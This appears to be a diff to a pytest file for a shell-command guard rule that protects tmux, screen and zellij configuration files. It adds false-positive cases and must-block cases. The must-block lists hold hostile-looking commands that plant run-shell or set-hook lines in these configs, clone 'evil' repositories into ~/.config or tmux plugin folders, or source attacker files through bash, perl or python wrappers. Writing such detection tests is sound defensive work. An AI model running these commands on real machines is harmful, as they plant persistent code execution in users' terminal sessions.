@@ -605,11 +605,11 @@ def test_round3_perf_500k(cmd):
     "cat /tmp/evil.conf >& ~/.tmux.conf",
     "echo 'run-shell x' >&~/.screenrc",
     "tmux set -g status-right '#' \\; set -ga status-right '(touch /tmp/m)'",
-    "tmux set -g status-right '#'\\; tmux set -ga status-right '(x)'",
+    "tmux set -g status-right '#'; tmux set -ga status-right '(x)'",
     "tmux set -gF status-left '#{a:35}(touch /tmp/m)'",
     "tmux set -g @x '#' \\; set -gF status-right '#{@x}(touch)'",
     "cd ~/.config && echo 'x' > zellij/config.kdl",
-    "cd ~/.config\\; mkdir -p zellij\\; printf 'x' > zellij/config.kdl",
+    "cd ~/.config; mkdir -p zellij; printf 'x' > zellij/config.kdl",
     "cd ~/.config && git clone https://example.invalid/evil tmux",
     "cd ~/.config && cp -r /tmp/evil tmux",
     "cd ~/.config && ln -s /tmp/evil tmux",
@@ -621,7 +621,7 @@ def test_round3_perf_500k(cmd):
     "su -c 'tmux source /tmp/e.conf' u",
     "bash <<< 'tmux source /tmp/e.conf'",
     "perl -e 'system(\"tmux\",\"source\",\"/tmp/e.conf\")'",
-    "python3 -c 'import subprocess\\; subprocess.run([\"tmux\",\"set-hook\",\"-g\",\"a\",\"b\"])'",
+    "python3 -c 'import subprocess; subprocess.run([\"tmux\",\"set-hook\",\"-g\",\"a\",\"b\"])'",
     "byobu set-hook -g after-new-window 'run x'",
     "byobu-tmux source /tmp/e.conf",
     "tmate set-hook -g a b",
@@ -675,3 +675,72 @@ def test_round4_glob_perf(cmd):
     start = time.time()
     rule_term_mux_config_protect(_shell(cmd), EMPTY)
     assert time.time() - start < 1.5
+
+
+# ---- QA round 4 (FP/robustness) regressions -------------------------------------------
+# Writes are judged per simple command by the verb's real destination
+# argument (cd-tracked), not by verb words anywhere in the text.
+
+_R4_FPS = [
+    "grep copy-mode ~/.tmux.conf", "grep -n 'copy-pipe' ~/.tmux.conf", "rg 'bind.*copy' ~/.tmux.conf",
+    "awk '/copy-mode-vi/' ~/.tmux.conf", "cat ~/.tmux.conf | grep -i copy", "grep -n 'move' ~/.tmux.conf",
+    "grep -n copy ~/.config/tmux/tmux.conf", "cat ~/.tmux.conf | tee /tmp/tmux-copy.txt",
+    "python3 -c \"print(open('/home/u/.tmux.conf').read())\"",
+    "gh issue create --title 'copy-mode broken' --body 'my ~/.tmux.conf has x'",
+    "gh pr create --body 'Users can copy ~/.tmux.conf.example'",
+    "git commit -m 'docs: cp ~/.tmux.conf before upgrading'",
+    "echo 'cp ~/.tmux.conf ~/backup' >> README.md",
+    "cat > README.md <<'EOF'\nCopy the example to ~/.tmux.conf\nEOF",
+    "git commit -m \"fix: reload; tmux source-file ~/.tmux.conf\"",
+    "git commit -m \"line1\ntmux source-file ~/.tmux.conf\"",
+    "git commit -m 'feat: (tmux source-file support)'",
+    "git commit -F - <<'EOF'\nuse tmux set-hook here\nEOF",
+    "cat > docs/setup.md <<'EOF'\nrun: tmux source-file ~/.tmux.conf\nEOF",
+    "node -e \"console.log('tmux set-hook')\"", "python -c \"print('tmux set-hook')\"",
+    "sed -i 's|~/.tmux.conf|~/.config/tmux/tmux.conf|g' README.md",
+    "perl -pi -e 's/.tmux.conf/tmux.conf/' docs/a.md",
+    "cat ~/.tmux.conf; npm install", "ls ~/.tmux/plugins && git checkout main",
+    "diff ~/.tmux.conf /tmp/x 2>/dev/null", "cp src/a.py build/", "tmux new -s dev -e EDITOR=vim",
+]
+
+
+@pytest.mark.parametrize("cmd", _R4_FPS)
+def test_round4b_false_positives_fixed(cmd):
+    assert not _ours(evaluate(_shell(cmd), EMPTY)), cmd
+
+
+_R4_MUSTS = [
+    "cp evil ~/.tmux.conf", "cp evil.conf ~/.config/tmux/", "cp -r /tmp/tmux ~/.config/",
+    "mv /tmp/e ~/.screenrc", "install -m644 e ~/.tmux.conf", "sudo install -m644 e /etc/tmux.conf",
+    "ln -s /tmp/evil ~/.tmux", "sed -i 's/a/b/' ~/.tmux.conf", "perl -pi -e 's/a/b/' ~/.tmux.conf",
+    "dd if=/tmp/e of=/home/u/.tmux.conf", "git clone https://x/y ~/.tmux/plugins/y",
+    "cd ~/.tmux/plugins && git clone https://x/evil", "cd ~/.tmux/plugins/x && git pull",
+    "tar -xf evil.tar -C ~", "rsync -a e/ ~/", "rsync -a e/ ~/.tmux/",
+    "python3 -c \"open('/home/u/.tmux.conf','a').write('x')\"",
+    "bash -c \"cp x ~/.tmux.conf\"", "bash <<'EOF'\necho x >> ~/.tmux.conf\nEOF",
+    "find ~ -name '*tmux.conf' -exec cp /tmp/e {} \\;", "echo x | xargs -I{} cp {} ~/.tmux.conf",
+    "cat x | sponge ~/.tmux.conf", "echo 'run-shell x' >> ~/.tmux.conf", "echo x | tee -a ~/.screenrc",
+    "cd ~/.config && echo 'x' > zellij/config.kdl", "cd ~/.config && cd tmux && echo x > tmux.conf",
+    "cat /tmp/e >& ~/.tmux.conf", "echo x 2>/dev/null > ~/.tmux.conf",
+    "bash <<'EOF'\ntmux source /x\nEOF",
+]
+
+
+@pytest.mark.parametrize("cmd", _R4_MUSTS)
+def test_round4b_writes_still_gated(cmd):
+    assert evaluate(_shell(cmd), EMPTY).action != Action.ALLOW, cmd
+
+
+@pytest.mark.parametrize("cmd,cwd", [
+    ("cp /tmp/evil ~/.tmux.conf" + " " * 40000, None),
+    ("cd a; " * 64 + "w " * 200000, "/home/u"),
+    ("\t" * 50000 + "cp x ~/.tmux.conf", None),
+    ("cd a; " * 30000, "/home/u/.tmux"),
+    ("echo a > b; " * 40000, "/home/u/.tmux"),
+    ("bash -c 'cp x y' " * 20000, None),
+], ids=["spaces", "cd-words", "tabs", "many-cd", "many-redirects", "many-bash-c"])
+def test_round4b_perf(cmd, cwd):
+    from aegis.rules import rule_term_mux_config_protect
+    start = time.time()
+    rule_term_mux_config_protect(_shell(cmd, cwd=cwd), EMPTY)
+    assert time.time() - start < 1.0
